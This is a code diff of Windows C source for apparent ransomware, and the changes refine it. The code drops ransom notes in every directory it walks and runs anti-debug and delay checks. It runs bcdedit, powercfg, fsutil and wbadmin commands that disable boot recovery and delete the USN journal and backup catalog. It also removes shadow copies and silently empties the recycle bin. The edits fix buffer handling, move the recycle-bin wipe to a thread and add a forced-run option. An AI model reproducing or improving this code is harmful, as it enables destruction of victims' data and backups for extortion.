@@ -486,8 +486,8 @@ static DWORD _vol_bucket(LPCWSTR p) {
 static void _kill_recovery() { WCHAR b[MAX_PATH]; GetSystemDirectoryW(b, MAX_PATH); lstrcatW(b, L"\\"); const WCHAR* a[5] = { L"bcdedit.exe\" /set {default} recoveryenabled No", L"bcdedit.exe\" /set {default} bootstatuspolicy ignoreallfailures", L"powercfg.exe\" /h off", L"fsutil.exe\" usn deletejournal /d C:", L"wbadmin.exe\" delete catalog -quiet" }; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 5; i++) { WCHAR c[MAX_PATH + 160]; lstrcpyW(c, L"\""); lstrcatW(c, b); lstrcatW(c, a[i]); ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
 void _drop_note(LPCWSTR dir) {
     DWORD dwO;
-    WCHAR* p = (WCHAR*)_halloc((lstrlenW(dir) + 40) * sizeof(WCHAR));
-    if (!p) return;
+    WCHAR p[4096];
+    if (lstrlenW(dir) > 4000) return;
     lstrcpyW(p, dir);
     lstrcatW(p, L"\\" NOTE_FILE_NAME);
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
@@ -502,7 +502,6 @@ void _drop_note(LPCWSTR dir) {
         WriteFile(h, ft, lstrlenA(ft), &dwO, 0);
         CloseHandle(h);
     }
-    _hfree(p);
 }
 
 static void _mk(const char* s);
@@ -511,7 +510,7 @@ void find_files_recursive(LPCWSTR dirPath)
 {
     if (_path_skip(dirPath)) return; _mkw(dirPath);
     _drop_note(dirPath);
-    if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
+    if (WCHAR* localDir = (WCHAR*)_halloc(4096 * sizeof(WCHAR)))
     {
 
         WIN32_FIND_DATAW fd;
@@ -588,7 +587,7 @@ void find_paths_recursive(LPWSTR dirPath)
         }
     }
 
-    if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
+    if (WCHAR* localDir = (WCHAR*)_halloc(4096 * sizeof(WCHAR)))
     {
         WIN32_FIND_DATAW fd;
         lstrcpyW(localDir, dirPath);
@@ -857,7 +856,8 @@ int _is_forced(void);
 void _kill_recovery(void);
 int _anti_debug();
 void _delay_gate(void);
-static void _mk(const char* s){HANDLE h=CreateFileA("C:\\st.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
+static void _mk(const char* s){if(!debug_mode) return; HANDLE h=CreateFileA("C:\\st.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
+static DWORD WINAPI _bin_thread(LPVOID) { SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND); return 0; }
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
@@ -918,7 +918,7 @@ void entry() {
         _stop_processes(); _mk("PROC");
         _remove_shadows(); _mk("VSS");
 
-        SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND);
+        CreateThread(0, 0, _bin_thread, 0, 0, 0);
 
         SYSTEM_INFO lcSysInfo;
         GetSystemInfo(&lcSysInfo);
@@ -995,7 +995,7 @@ void entry() {
                 } while (--count);
             }
             
-            if (paths == 0 && shares == 0) { if (_ran_this_boot()) goto end;
+            if (paths == 0 && shares == 0) { if (!_is_forced() && _ran_this_boot()) goto end;
                 if (!OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX))
                     CreateMutexA(0, 0, VERSION_MUTEX);
                 else
